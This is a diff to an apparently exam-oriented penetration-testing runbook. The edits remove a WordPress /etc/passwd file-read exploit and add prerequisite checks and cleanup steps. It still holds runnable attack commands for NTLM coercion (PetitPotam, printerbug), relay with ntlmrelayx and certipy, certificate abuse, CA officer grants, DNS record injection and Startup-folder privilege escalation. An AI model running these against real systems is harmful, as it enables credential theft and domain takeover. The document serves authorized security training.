@@ -850,19 +850,14 @@ searchsploit --disable-colour --title 'WordPress <PLUGIN_OR_THEME>' '<VERSION>'
 searchsploit -x <EDB_ID>
 ```
 
-ColdBoxEasy example: Site Editor through 1.1.1 maps to EDB-ID 44340 and CVE-2018-7422. This is a pre-foothold file-read check, not post-exploitation enumeration. Use it only after the plugin and affected version match:
-
-```bash
-searchsploit -x 44340
-curl -sS -i --get \
-  '<WORDPRESS_ROOT>/wp-content/plugins/site-editor/editor/extensions/pagebuilder/includes/ajax_shortcode_pattern.php' \
-  --data-urlencode 'ajax_path=/etc/passwd'
-```
+For a file-read candidate, derive the request path and parameter from the
+reviewed source of the exact installed component. Test one permitted known
+file first; a scanner match or a guessed path is not a confirmed read.
 
 | Result | Next |
 | --- | --- |
 | Plugin or theme and affected version confirmed | **EXP-01** with the saved local source. |
-| Site Editor returns the requested local file | **WREAD-01**. |
+| Reviewed file-read candidate returns the exact requested file | **WREAD-01**. |
 | A permitted credential works | **WEB-09**. |
 | More WordPress paths appear | **WEB-04**. |
 | Only a version hint or low-confidence match appears | **WEB-03**. |
@@ -2423,18 +2418,43 @@ Remove the output file after reading it.
 
 ## WPRIV-06. Can a startup folder launch your file?
 
+Enter only after WIN-02 identifies an all-users Startup directory writable by
+this token, a reviewed source executable, and an expected administrator logon.
+Record the exact source and destination; choose a fresh destination leaf.
+
+Check the source, directory ACL, and absent destination first:
+
 ```powershell
-Copy-Item 'C:\Users\Public\payload.exe' "C:\ProgramData\Microsoft\Windows\Start Menu\Programs\StartUp\owb.exe"
+$source = '<REVIEWED_EXECUTABLE_ABSOLUTE_PATH>'
+$destination = '<FRESH_ALL_USERS_STARTUP_LEAF>'
+$startup = Split-Path -Parent $destination
+Get-Item -LiteralPath $source, $startup
+Get-Acl -LiteralPath $startup | Format-List
+Test-Path -LiteralPath $destination
 ```
 
-Another administrator must sign in for the file to run.
+Only when the source is the reviewed executable, the observed directory ACL
+permits this write, and `Test-Path` returns `False`, copy without overwriting:
+
+```powershell
+$expected = (Get-FileHash -Algorithm SHA256 -LiteralPath $source).Hash
+[System.IO.File]::Copy($source, $destination, $false)
+Get-FileHash -Algorithm SHA256 -LiteralPath $destination
+```
+
+Compare the destination hash with `$expected`. The file runs only if an
+administrator later signs in and the Startup path is consumed in that logon.
+Do not trigger or assume a logon merely to make the technique work.
 
 | Result | Next |
 | --- | --- |
-| Process runs after logon | **WIN-01**. |
-| Nothing starts | Check the folder ACL and the logon event; **PAUSE-COVERAGE**. |
+| Destination exists, source is absent, or ACL denies the write | Do not overwrite; return to **WIN-02** for another observed lead. |
+| Copy and hashes match, but no administrator logon occurs | Keep the trigger unresolved at **PAUSE-COVERAGE**. |
+| Process runs after the expected logon | Verify its actual token and host at **WIN-01**; execution alone is not administrator proof. |
+| Logon occurs but nothing starts | Check the exact Startup path and logon event; **PAUSE-COVERAGE**. |
 
-Delete the file when done.
+Remove only the leaf created in this attempt, after its path and hash still
+match the recorded copy. Preserve an unexpected or changed file for review.
 
 ## WPRIV-07. Is a reviewed driver loadable with SeLoadDriverPrivilege?
 
@@ -2645,7 +2665,7 @@ The request leaves a `.pfx`; delete it after authentication if unused: `rm -i ad
 ## ADCS-03. Does the certificate authenticate as that principal?
 
 ```bash
-certipy-ad auth -pfx 'administrator.pfx' -dc-ip '<DC_IP>'
+certipy-ad auth -pfx '<ISSUED_PFX>' -dc-ip '<DC_IP>'
 ```
 
 This returns a TGT and, for a DC-issued cert, often the account's NT hash.
@@ -2656,7 +2676,8 @@ This returns a TGT and, for a DC-issued cert, often the account's NT hash.
 | Auth fails | **ADCS-01**; check UPN, template and issuance time. |
 | Clock or DC mismatch | **PAUSE-ROUTE**. |
 
-Remove the issued material when done: `rm -i administrator.pfx administrator.ccache`.
+Remove only the issued PFX and ccache created in this attempt after recording
+their exact paths; do not delete another certificate or ticket by name alone.
 
 ## ADCS-04. Is web enrolment exposed?
 
@@ -2749,20 +2770,22 @@ An Any-Purpose certificate authenticates as you for any service. For another pri
 
 **Optional.** Safe to skip under exam time pressure.
 
-**Optional.** Safe to skip under exam time pressure.
-
 ESC5 needs write rights on the CA object or its configuration. Check with the find output, then grant yourself officer:
 
 ```bash
 certipy-ad ca -u '<USERNAME>@<DOMAIN>' -p '<PASSWORD>' -ca '<CA_NAME>' -add-officer '<USERNAME>' -dc-ip '<DC_IP>'
 ```
 
-ESC11 relays NTLM to the CA's RPC interface, so use **RELAY-02** with `-t 'http://<CA_HOST>'` or the RPC relay target from the reviewed tool.
+For ESC11, confirm that the observed CA does not enforce encryption for RPC
+enrollment, and that the relayed principal can enroll in a suitable template.
+Use the RPC-specific branch at **RELAY-02**. An HTTP enrollment target belongs
+to ESC8 and does not test ESC11.
 
 | Result | Next |
 | --- | --- |
 | Officer granted | **ADCS-06**. |
-| Only ESC11 reported | **RELAY-02** against the CA. |
+| ESC11 reported with a suitable template and an authorized authentication source | **RELAY-02** against the CA's RPC interface. |
+| ESC11 label only, without the RPC or enrollment prerequisites | Keep the missing facts at **ADCS-01**; do not start a relay. |
 | Neither right | **ADCS-01**. |
 
 ## ADCS-10. Is certificate mapping weak (ESC9/ESC10)?
@@ -2795,7 +2818,10 @@ Coercion, relay, delegation and domain trusts. Each task assumes a validated dom
 
 ## COERCE-01. Does the target authenticate to a listener?
 
-Start a capture first: reuse the RELAY-01 capture, or start it here.
+Start a capture first only if no relay listener is already active. When
+**RELAY-02** has started its protocol-specific listener, leave that listener
+running and use only the matching trigger below; a second capture service can
+compete for the same port.
 
 ```bash
 responder -I '<IFACE>' -A
@@ -2808,11 +2834,14 @@ python3 PetitPotam.py -d '<DOMAIN>' -u '<USERNAME>' -p '<PASSWORD>' '<KALI_IP>' 
 python3 printerbug.py '<DOMAIN>/<USERNAME>:<PASSWORD>@<TARGET_IP>' '<KALI_IP>'
 ```
 
-A captured NetNTLMv2 hash proves coercion.
+A captured NetNTLMv2 hash or an authentication received by the active relay
+listener proves the trigger reached Kali. Neither proves the relay target
+accepted it.
 
 | Result | Next |
 | --- | --- |
 | Hash captured | **PASS-02** to crack it, or **RELAY-02** to relay it. |
+| Active relay listener received authentication | Read the protocol-specific result at **RELAY-02**. |
 | Capture passively before coercing | **RELAY-01**. |
 | No authentication arrives | Check the interface and target service; **PAUSE-COVERAGE**. |
 | RPC denied | **AD-03** on another host. |
@@ -2836,7 +2865,9 @@ Stop the capture with Ctrl-C when the window closes.
 
 ## RELAY-02. Can the authentication be relayed?
 
-SMB signing must be off on the target. Relay to LDAP for a machine account and RBCD:
+Choose one observed relay target and its protocol before starting a listener.
+For an LDAP/RBCD lead, confirm that the destination accepts the selected LDAP
+relay and that the account and computer-control prerequisites are met:
 
 ```bash
 ntlmrelayx.py -t ldaps://'<DC_IP>' -smb2support --delegate-access
@@ -2848,14 +2879,26 @@ Use `--delegate-access` to create a new machine account and grant it RBCD, or th
 ntlmrelayx.py -t ldaps://'<DC_IP>' -smb2support --escalate-user '<CONTROLLED_COMPUTER>$'
 ```
 
-Run **COERCE-01** against a target in the same window, then read the delegation. Stop the relay with Ctrl-C.
+For an ESC11 lead from **ADCS-09**, target the observed CA's RPC enrollment
+interface only when request encryption is not enforced and the relayed account
+can enroll in the selected template. The CA name and template come from the
+enumeration result; HTTP is a different enrollment path:
+
+```bash
+certipy-ad relay -target 'rpc://<CA_HOST>' -ca '<CA_NAME>' -template '<ENROLLABLE_TEMPLATE>'
+```
+
+Start the selected relay listener before using the trigger at **COERCE-01**.
+When that task is entered from here, skip its separate Responder capture.
+Stop the relay with Ctrl-C after the result is recorded.
 
 | Result | Next |
 | --- | --- |
 | Machine account created and RBCD set | **AD-16** for the ticket and shell path. |
-| LDAP signing required | Relay to SMB or HTTP instead, or **PAUSE-COVERAGE**. |
-| SMB signing enforced | Record it; relay that host by LDAP/HTTP or pick another target. |
-| No authentication | **COERCE-01**. |
+| Certificate and private key issued to the intended relayed account | **ADCS-03** for that exact issued PFX. |
+| LDAP signing or channel binding blocks this target | Record the denial; **PAUSE-COVERAGE** unless another relay endpoint is independently observed. |
+| CA enforces RPC request encryption, or the template denies enrollment | Return to **ADCS-09** with the failed prerequisite; do not switch to HTTP automatically. |
+| No authentication reaches the active listener | **COERCE-01** for the exact trigger and interface. |
 
 ## DELEG-01. Which delegation rights exist?
 
@@ -2936,7 +2979,9 @@ impacket-getTGT '<TRUSTED_DOMAIN>/<USERNAME>:<PASSWORD>' -dc-ip '<TRUSTED_DC_IP>
 
 ## ADIDNS-01. Can a DNS record be added?
 
-Enter with write rights over the AD-integrated zone.
+Enter with write rights over the AD-integrated zone and an observed service
+that resolves the selected name. Keep the original record or its absence for
+recovery; do not replace an existing record just because the add failed.
 
 ```bash
 python3 dnstool.py -u '<DOMAIN>\<USERNAME>' -p '<PASSWORD>' -r '<NAME>' -a add -t A -d '<KALI_IP>' '<DC_IP>'
@@ -2945,9 +2990,14 @@ nslookup '<NAME>' '<DC_IP>'
 
 | Result | Next |
 | --- | --- |
-| Record resolves to Kali | Point the service that trusts that name at you. |
+| Record resolves to Kali and the observed service uses that name | Return to that service's task at **NET-05**. If an authorized NTLM authentication reaches the listener, use **RELAY-02** only with a separately verified relay target. |
+| Record resolves but no service is known to use it | Keep the DNS change as a lead, then **PAUSE-COVERAGE**; resolution alone is not execution or authentication. |
 | Add denied | **GAP-ACCESS**. |
-| Existing record | Use `-a modify` once. |
+| Existing record | Inspect its owner, value, and recovery plan before any modification; otherwise **PAUSE-RECOVERY**. |
+
+After the permitted test, remove only a record created in this attempt when
+its current owner and value still match the recorded change. Preserve any
+unexpected change for recovery review.
 
 ## DNSADM-01. Is the DNS service loading an arbitrary DLL?
 
@@ -3488,44 +3538,24 @@ rm -i snmp.txt
 
 Confirm the engine from its response before picking a client. One supplied identity per endpoint.
 
-## DB-01. Can the assigned identity establish a database session?
+## DB-01. Which observed database endpoint should this identity test?
 
-PostgreSQL from Kali, using the port reported by the scan:
-
-```bash
-psql -h '<TARGET_IP>' -p '<PORT>' -U '<USERNAME>' -d postgres
-```
-
-MySQL or MariaDB in an explicitly non-TLS lab:
-
-```bash
-mariadb --no-defaults --protocol=tcp --connect-timeout=5 --host='<TARGET_IP>' --port='<PORT>' --user='<USERNAME>' --password --disable-ssl
-```
-
-`psql` prompts when the server requests a password and negotiates TLS when it is
-offered. For verified TLS use `PGSSLMODE=verify-full
-PGSSLROOTCERT='<CA>'` with the certificate hostname. For MariaDB use `--ssl
---ssl-ca='<CA>' --ssl-verify-server-cert`. Do not fall back to plaintext after a
-trust failure.
-
-From a shell on the target, when the account is bound to loopback:
-
-```bash
-mariadb --no-defaults --protocol=tcp --connect-timeout=5 --host='127.0.0.1' --port='<PORT>' --user='<USERNAME>' --password
-```
-
-`--password` prompts, so the value stays out of `ps`. `-p'<PASSWORD>'` is the same login with the value in argv.
+Enter with a database engine and endpoint observed in service enumeration,
+plus an authorized account or an explicitly permitted default-credential
+test. Choose that engine's authentication task. Use a target-local socket or
+loopback address only from a shell on the target. A certificate or hostname
+failure is a transport fact, not a password verdict; keep the assigned trust
+material and do not fall back to plaintext.
 
 | Result | Next |
 | --- | --- |
-| PostgreSQL `psql` prompt | **DB-19**. |
-| MySQL or MariaDB prompt | **DB-15**. |
+| PostgreSQL endpoint and authorized role | **DB-18** for TCP or observed target-local peer/socket authentication. |
+| MySQL or MariaDB endpoint and authorized account | **DB-14** for observed TCP or target-local socket authentication. |
 | H2 Console or an H2 JDBC URL | **H2-01**. |
 | Engine is MSSQL with an ODBC client | **DB-03**. |
 | Oracle listener identified | **DB-21**. |
-| Password or account denied | **NET-05**. |
-| Certificate or hostname failure | **PAUSE-ROUTE**. |
-| Refused, timeout or DNS failure | **NET-03** or **PAUSE-ROUTE**. |
+| Engine or endpoint remains ambiguous | **NET-03** before selecting an authentication command. |
+| No authorized account or permitted default test | **GAP-ACCESS**; return to another observed service at **NET-05**. |
 
 ## DB-02. What can this role inspect that changes the next question?
 
@@ -3850,7 +3880,7 @@ An exposed listener with supplied or default credentials is the prerequisite.
 
 # postgresql
 
-Start at DB-18 from Kali with the host and port reported by the scan. Use the
+Enter from DB-01 at DB-18 with the host and port reported by the scan. Use the
 `postgres` database when no application database is known. After login, DB-19
 records the role and DB-07 tests whether it can run a server-side program.
 
@@ -3863,11 +3893,12 @@ once. Do not spray password guesses.
 From Kali, connect to the reported TCP port. This is the normal first command:
 
 ```bash
-psql -h '<TARGET_IP>' -p '<PORT>' -U postgres -d postgres
+psql -h '<TARGET_IP>' -p '<PORT>' -U '<AUTHORIZED_ROLE>' -d '<DATABASE>'
 ```
 
 `-h` is the target, `-p` is the scan port, `-U` is the PostgreSQL role and `-d`
-is the initial database. Keep a nonstandard port such as `5437`. `psql` prompts
+is the initial database; use `postgres` when no application database is known.
+Keep the observed port. `psql` prompts
 for the password and negotiates TLS when the server offers it.
 
 Only from a shell on the target, try peer authentication over its Unix socket:
@@ -4085,40 +4116,43 @@ otherwise from a shell.
 
 # mysql
 
-Target-local or supplied-account MySQL/MariaDB. From a shell start at DB-14; from
-Kali, DB-01 proves the endpoint first. Confirm the engine and the exact identity
+Target-local or supplied-account MySQL/MariaDB. DB-01 selects DB-14 after the
+engine and endpoint are observed. Confirm the exact identity
 before each step, and keep the client `--no-defaults` first so a local `my.cnf`
 cannot redirect the connection.
 
-## DB-14. Can the observed MySQL identity authenticate over socket or loopback?
+## DB-14. Can the observed MySQL identity authenticate via this endpoint?
 
-Enter when DB-01 reached a MySQL/MariaDB prompt, or a supplied account and one
-observed endpoint are both in scope.
+Enter from DB-01 with an observed MySQL/MariaDB endpoint and an authorized
+account or explicitly permitted default-credential test. Do not repeat an
+already successful login.
 
-Question: Which local path does this account accept?
+Question: Which observed connection path does this account accept?
 
-Socket first, when `ss -lx` or `/var/run/mysqld` shows one:
-
-```bash
-mysql --no-defaults --protocol=socket --socket='<ABSOLUTE_SOCKET>' --user='<USERNAME>' --password --connect-timeout=5
-```
-
-If the account is TCP-only:
+From a target shell only, use an observed Unix socket when `ss -lx` or a
+server configuration names its exact path:
 
 ```bash
-mysql --no-defaults --protocol=tcp --host='127.0.0.1' --port='<PORT>' --user='<USERNAME>' --password --connect-timeout=5 --disable-ssl
+mariadb --no-defaults --protocol=socket --socket='<ABSOLUTE_SOCKET>' --user='<USERNAME>' --password --connect-timeout=5
 ```
 
-`--password` prompts, so the value stays out of `ps`; `-p'<PASSWORD>'` is the
-argv form. `127.0.0.1` only from a shell on the target. With the `mysql` client
-use `--ssl-mode=DISABLED` in place of `--disable-ssl`. Do not replace a supplied
-account with `root` guesses yet.
+For an observed TCP endpoint, use its reachable host from the current shell:
+
+```bash
+mariadb --no-defaults --protocol=tcp --host='<OBSERVED_HOST>' --port='<PORT>' --user='<USERNAME>' --password --connect-timeout=5
+```
+
+`--password` prompts, so the value stays out of `ps`. Use `127.0.0.1` only
+from a shell on the target. Substitute the installed `mysql` client if
+`mariadb` is unavailable. If the endpoint requires verified TLS, add that
+client's CA and hostname-verification options; do not disable TLS after a
+trust failure or replace a supplied account with guessed usernames.
 
 | Result | Next |
 | --- | --- |
 | Client prompt | **DB-15**. |
-| Password or account denied | **DB-01** with the supplied identity, else **GAP-ACCESS**. |
-| TLS required | Add `--ssl --ssl-ca='<CA>' --ssl-verify-server-cert`, or `--ssl-mode=REQUIRED` with the `mysql` client, and retry once. |
+| Password or account denied | Recheck this one authorized identity and endpoint; otherwise **GAP-ACCESS**. |
+| TLS required or certificate rejected | Use the assigned CA and the installed client's verification options, then retry once; otherwise **PAUSE-ROUTE**. |
 | Refused or timeout | **NET-03**. |
 
 ## DB-15. What does this MySQL identity read that changes the next step?
@@ -4626,7 +4660,8 @@ xdpyinfo -display '<TARGET_IP>:0'
 
 | Result | Next |
 | --- | --- |
-| Access granted | Capture the screen with `xwd` or read the display. |
+| Access granted and a permitted screen read yields a concrete service or credential lead | Record its source privately, then **NET-05** for the observed service or **PASS-02** for a captured hash. |
+| Access granted but nothing relevant is visible | **PAUSE-COVERAGE**; display access alone is not a host shell. |
 | Access denied | **PAUSE-COVERAGE**. |
 
 # squid
@@ -8043,7 +8078,9 @@ Any-Purpose authenticates you to any service, not another user.
 
 ## ADCS-09. What decides this step?
 
-CA object or RPC control reaches officer rights or relay.
+CA object write rights can lead to officer control. ESC11 needs a CA RPC
+enrollment endpoint without enforced request encryption, an enrollable
+template, and an authorized source of NTLM authentication before relay.
 
 ## ADCS-10. What decides this step?
 
@@ -8059,7 +8096,10 @@ Analyze mode captures NetNTLM without answering.
 
 ## RELAY-02. What decides this step?
 
-LDAP relay with delegate-access creates RBCD from machine auth.
+The observed relay target and protocol decide the branch: LDAP/RBCD needs its
+account and computer-control prerequisites; ESC11 uses the CA RPC enrollment
+interface and an eligible template. Authentication reaching a listener is not
+proof that either target accepted it.
 
 ## DELEG-01. What decides this step?
 
@@ -8079,7 +8119,8 @@ A listed trust is only reachable with an identity valid on the other side.
 
 ## ADIDNS-01. What decides this step?
 
-A DNS record can point a trusted name at Kali.
+A DNS record resolving to Kali matters only when an observed service uses that
+name. Resolution alone does not prove authentication or execution.
 
 ## DNSADM-01. What decides this step?
 
@@ -8168,7 +8209,9 @@ An elevated task can run as SYSTEM without a service change.
 
 ## WPRIV-06. What decides this step?
 
-An all-users startup entry runs at the next administrator logon.
+A writable all-users Startup path, reviewed executable, and expected
+administrator logon are separate prerequisites. A copied file alone does not
+prove privileged execution; verify the resulting process token.
 
 ## WPRIV-07. What decides this step?
 
@@ -8258,7 +8301,8 @@ partial output when an agent stalls.
 
 ## DB-01. What decides this step?
 
-The engine is confirmed before a client and one identity are used.
+The observed engine, endpoint, and authorized identity choose the specific
+authentication task. A transport error is not a credential verdict.
 
 ## DB-02. What decides this step?
 
@@ -8315,7 +8359,9 @@ A UDF writes a shared object into the plugin directory.
 
 ## DB-14. What decides this step?
 
-The socket exists only when the server binds one; loopback TCP is the fallback when it does not. TLS is a transport condition, not a credential verdict.
+An observed Unix socket is usable only from a shell on the target. TCP uses
+the endpoint reachable from the current shell; loopback is target-local. TLS
+is a transport condition, not a credential verdict.
 
 ## DB-15. What decides this step?
 
@@ -8440,7 +8486,8 @@ NTP matters mainly for Kerberos clock skew.
 
 ## X11-01. What decides this step?
 
-An open X server can be read without authentication.
+An open display is a lead; a permitted read and concrete finding decide the
+next service or credential task. Display access alone is not a host shell.
 
 ## SQUID-01. What decides this step?
 
